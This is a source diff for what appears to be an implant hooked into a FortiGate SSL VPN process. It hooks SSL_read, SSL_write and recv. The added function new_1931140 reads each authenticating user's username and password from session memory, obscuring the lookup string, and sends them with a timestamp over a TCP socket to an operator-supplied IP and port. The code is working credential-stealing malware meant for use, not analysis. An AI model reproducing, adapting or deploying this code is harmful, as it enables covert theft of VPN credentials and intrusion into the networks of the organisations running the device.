@@ -66,6 +66,19 @@ typedef int (*ptrgetpeername)(int sockfd, struct sockaddr* addr, socklen_t* addr
 typedef int (*ptrSSL_read)(SSL* ssl, void* buf, int num);
 typedef int (*ptrSSL_write)(SSL* ssl, const void* buf, int num);
 
+typedef int (* ptrnew_1931140)(unsigned long long a1, unsigned long long a2,  char* a3);
+
+typedef char* (*newptr_18D3C00)(unsigned long long a1,  char* a2);
+
+typedef time_t (*ptrtime)(time_t* timer);
+
+typedef struct tm* (*ptrlocaltime)(const time_t* timer);
+
+typedef size_t (*ptrstrftime)(char* str, size_t maxsize, const char* format, const struct tm* timeptr);
+typedef int (*ptrsprintf)(char* s, const char* format, ...);
+
+typedef void* (*ptrmemcpy)(void* dest, const void* src, size_t n);
+typedef size_t (*ptrstrlen)(const char* s);
 
 #define FG7412_RECV_ADDR		0x381400
 #define FG7412_SSLREAD_ADDR		0x38Ed00
@@ -74,7 +87,6 @@ typedef int (*ptrSSL_write)(SSL* ssl, const void* buf, int num);
 #define FG7412_PTR_ENTRY		(FG7412_SSLREAD_ADDR - 0x60)
 
 #define FG7412_DATA_ENTRY		0x4F5BEF0
-
 
 #define RETADDRESS_LOOP			8
 
@@ -105,7 +117,6 @@ struct FG7412_PTR_STRCUT {
 #else
 __attribute__((aligned(256)))
 #endif
-//38ECa0-38F770=ac0, code address: 38ED00
 int SSL_read_new(SSL* ssl, void* buf, int num) {
 	
 	long long ret = 0;
@@ -120,7 +131,6 @@ int SSL_read_new(SSL* ssl, void* buf, int num) {
 	ptrSSL_read lpSSL_read = (ptrSSL_read)lpptr->ssl_read;
 	ptrsend lpsend = (ptrsend)(lpptr->send);
 	char* mydata = baseaddr + FG7412_DATA_ENTRY;
-
 	
 	unsigned long long ret_addrs[16] ;
 	unsigned long long current_rbp;
@@ -183,7 +193,7 @@ int SSL_read_new(SSL* ssl, void* buf, int num) {
 	if (mydata[0] && ret_val > 0) {
 
 		//struct sockaddr_in sa;
-		//ptrgetpeername lpgetpeername = (ptrgetpeername)(baseaddr + 0x4A3C350);
+		//ptrgetpeername lpgetpeername = *(ptrgetpeername*)(baseaddr + 0x4A3C350);
 		//struct MY_PACKET_STRCUT mystruct;
 		//mystruct.regaddr = (unsigned long long)ret_addr - (unsigned long long)lpptr->base;
 		//ret = lpsend(sock, (char*)&mystruct, sizeof(struct MY_PACKET_STRCUT), 0);
@@ -198,9 +208,9 @@ int SSL_read_new(SSL* ssl, void* buf, int num) {
 		}
 		
 		/*
-		ptropen lpopen = (ptropen)(baseaddr + 0x4A3FDD0);
-		ptrwrite lpwrite = (ptrwrite)(baseaddr + 0x4A41488);
-		ptrclose lpclose = (ptrclose)(baseaddr + 0x4A3F668);
+		ptropen lpopen = *(ptropen*)(baseaddr + 0x4A3FDD0);
+		ptrwrite lpwrite = *(ptrwrite*)(baseaddr + 0x4A41488);
+		ptrclose lpclose = *(ptrclose*)(baseaddr + 0x4A3F668);
 		char filename[256];
 		filename[0] = '/';
 		filename[1] = 's';
@@ -311,7 +321,7 @@ int SSL_write_new(SSL* ssl, void* buf, int num) {
 	if (mydata[0] && ret_val > 0) {
 
 		//struct sockaddr_in sa;
-		//ptrgetpeername lpgetpeername = (ptrgetpeername)(baseaddr + 0x4A3C350);
+		//ptrgetpeername lpgetpeername = *(ptrgetpeername*)(baseaddr + 0x4A3C350);
 		//struct MY_PACKET_STRCUT mystruct;
 		//mystruct.regaddr = (unsigned long long)ret_addr - (unsigned long long)lpptr->base;
 		//ret = lpsend(sock, (char*)&mystruct, sizeof(struct MY_PACKET_STRCUT), 0);
@@ -326,9 +336,9 @@ int SSL_write_new(SSL* ssl, void* buf, int num) {
 		}
 
 		/*
-		ptropen lpopen = (ptropen)(baseaddr + 0x4A3FDD0);
-		ptrwrite lpwrite = (ptrwrite)(baseaddr + 0x4A41488);
-		ptrclose lpclose = (ptrclose)(baseaddr + 0x4A3F668);
+		ptropen lpopen = *(ptropen*)(baseaddr + 0x4A3FDD0);
+		ptrwrite lpwrite = *(ptrwrite*)(baseaddr + 0x4A41488);
+		ptrclose lpclose = *(ptrclose*)(baseaddr + 0x4A3F668);
 		char filename[256];
 		filename[0] = '/';
 		filename[1] = 's';
@@ -424,8 +434,175 @@ int recv_new(int fd, char* buf, int n, int flag) {
 	}
 	return ret_val;
 }
-#endif
 
+
+#ifdef _WIN32
+#else
+__attribute__((aligned(256)))
+#endif
+int  new_1931140(unsigned long long  a1, unsigned long long  a2,  char* a3)
+{
+	long long ret = 0;
+
+	char* regrip = 0;
+#ifdef _WIN32
+#else
+	__asm__ volatile("lea 0(%%rip), %0" : "=r"(regrip));
+#endif
+	char* codeaddr = (char*)((unsigned long long)regrip & 0xffffffffff00);
+	char* remote_code = codeaddr + (FG7412_SSLREAD_ADDR - FG7412_SSLREAD_ADDR) - 0x60;
+	struct FG7412_PTR_STRCUT* lpptr = (struct FG7412_PTR_STRCUT*)remote_code;
+	char* baseaddr = lpptr->base;
+
+	unsigned long long ret_addrs[16];
+	unsigned long long current_rbp;
+
+	// 1. 获取当前的 rbp 基址
+	__asm__ __volatile__(
+		"movq %%rbp, %0\n\t"
+		: "=r"(current_rbp)
+		:
+		: "memory"
+	);
+
+	// 2. 循环追溯
+	for (int i = 0; i < RETADDRESS_LOOP; i++) {
+		// 安全校验：防止剥洋葱剥到非法内存导致崩溃
+		if (current_rbp == 0 || (current_rbp & 0x7) != 0) {
+			break;
+		}
+
+		unsigned long long next_rbp = 0;
+		unsigned long long ret_addr = 0;
+
+		// 核心汇编：把 current_rbp 当作输入传进去
+		__asm__ __volatile__(
+			"movq (%2), %0\n\t"       // %0 = next_rbp, 读取 [current_rbp]
+			"movq 8(%2), %1\n\t"      // %1 = ret_addr, 读取 [current_rbp + 8]
+			: "=r"(next_rbp), "=r"(ret_addr)
+			: "r"(current_rbp)        // %2 绑定到 current_rbp
+			: "memory"
+		);
+
+		// 保存当前层的返回地址
+		ret_addrs[i] = ret_addr - (unsigned long long)baseaddr;
+
+		// 将游标移向上一层
+		current_rbp = next_rbp;
+	}
+
+	ptrnew_1931140 lp1931140 = (ptrnew_1931140)(baseaddr + 0x1931140);
+	int result = lp1931140(a1,a2,a3);
+
+	ptrsend lpsend = (ptrsend)(lpptr->send);
+	char* mydata = baseaddr + FG7412_DATA_ENTRY;
+
+	ptrclose lpclose = *(ptrclose*)(baseaddr + 0x4A3F668);
+
+	if (mydata[0] == 0) {
+		mydata[0] = 1;
+
+		ptrconnect lpconnect = *(ptrconnect*)(baseaddr + 0x4A3FBE0);
+		ptrsocket lpsocket = *(ptrsocket*)(baseaddr + 0x4A3FDE0);
+		int sock = lpsocket(AF_INET, SOCK_STREAM, 0);
+		if (sock >= 0) {
+			struct sockaddr_in sa;
+			sa.sin_family = AF_INET;
+			sa.sin_port = (unsigned long)lpptr->port;
+			sa.sin_addr.s_addr = (unsigned long)lpptr->ip;
+			ret = lpconnect(sock, (sockaddr*)&sa, sizeof(struct sockaddr_in));
+			if (ret == 0) {
+				*(int*)(mydata + 4) = sock;
+			}
+			else {
+				mydata[0] = 0;
+				lpclose(sock);
+				*(int*)(mydata + 4) = -1;
+			}
+		}
+	}
+	int sock = *(int*)(mydata + 4);
+	if (mydata[0] && result == 0) {
+
+		//struct sockaddr_in sa;
+		//ptrgetpeername lpgetpeername = *(ptrgetpeername*)(baseaddr + 0x4A3C350);
+		//struct MY_PACKET_STRCUT mystruct;
+		//mystruct.regaddr = (unsigned long long)ret_addr - (unsigned long long)lpptr->base;
+		//ret = lpsend(sock, (char*)&mystruct, sizeof(struct MY_PACKET_STRCUT), 0);
+		
+		//lpsend(sock, (char*)ret_addrs, sizeof(unsigned long long)* RETADDRESS_LOOP, 0);
+
+		newptr_18D3C00 lpptr_18D3C00 = (newptr_18D3C00)(baseaddr + 0x18D3C00);
+		char* lpusername = baseaddr + 0x32B0DAD;
+		char * username = lpptr_18D3C00(*(unsigned long long*)(a1 + 720), lpusername);
+		char szcredential[64];
+		szcredential[0] = 'c';
+		szcredential[1] = 'r';
+		szcredential[2] = 'e';
+		szcredential[3] = 'd';
+		szcredential[4] = 'e';
+		szcredential[5] = 'n';
+		szcredential[6] = 't';
+		szcredential[7] = 'i';
+		szcredential[8] = 'a';
+		szcredential[9] = 'l';
+		szcredential[10] = 0;
+		char* password = lpptr_18D3C00(*(unsigned long long*)(a1 + 720), szcredential);
+		
+		ptrtime lptime = *(ptrtime*)(baseaddr + 0x4A408A0);
+		//ptrstrftime lpstrftime = (ptrstrftime)(baseaddr + 0x4A41008);
+		//ptrlocaltime lplocaltime = (ptrlocaltime)(baseaddr + 0x4A40510);
+		
+		time_t now = lptime(0);
+		//struct tm* tm_info = lplocaltime(&now);
+		//char buffer[256];
+		//lpstrftime(buffer, sizeof(buffer), "%Y-%m-%d %H:%M:%S", tm_info);
+		char buf[1024];
+		//ptrsprintf lpsprintf = (ptrsprintf)(baseaddr + 0x4A3E7B0);
+
+		ptrmemcpy lpmemcpy = *(ptrmemcpy*)(baseaddr + 0x4A3F258);
+		ptrstrlen lpstrlen = *(ptrstrlen*)(baseaddr + 0x4A3D0A0);
+		int usernamelen = lpstrlen(username);
+		int passwordlen = lpstrlen(password);
+		int pos = 0;
+		lpmemcpy(buf + pos, username, usernamelen+1);
+		pos += usernamelen + 1;
+		lpmemcpy(buf + pos, password, passwordlen + 1);
+		pos += passwordlen + 1;
+		lpmemcpy(buf + pos, &now, 8);
+		pos += 8;
+
+		ret = lpsend(sock, (char*)buf, pos, 0);
+		if (ret < 0) {
+			lpclose(sock);
+			mydata[0] = 0;
+			*(int*)(mydata + 4) = -1;
+		}
+
+		/*
+		ptropen lpopen = *(ptropen*)(baseaddr + 0x4A3FDD0);
+		ptrwrite lpwrite = *(ptrwrite*)(baseaddr + 0x4A41488);
+		ptrclose lpclose = *(ptrclose*)(baseaddr + 0x4A3F668);
+		char filename[256];
+		filename[0] = '/';
+		filename[1] = 's';
+		filename[2] = 's';
+		filename[3] = 'l';
+		filename[4] = 'v';
+		filename[5] = 'p';
+		filename[6] = 'n';
+		filename[7] = 'd';
+		filename[8] = 0;
+		int lfd = lpopen(filename, O_WRONLY | O_CREAT | O_APPEND, 0644);
+		ssize_t bytes_written = lpwrite(lfd, buf, ret_val);
+		lpclose(lfd);
+		*/
+	}
+
+	return result;
+}
+
+#endif
 
 // gcc  -m64 -fno-stack-protector ./main.cpp -o main 
 
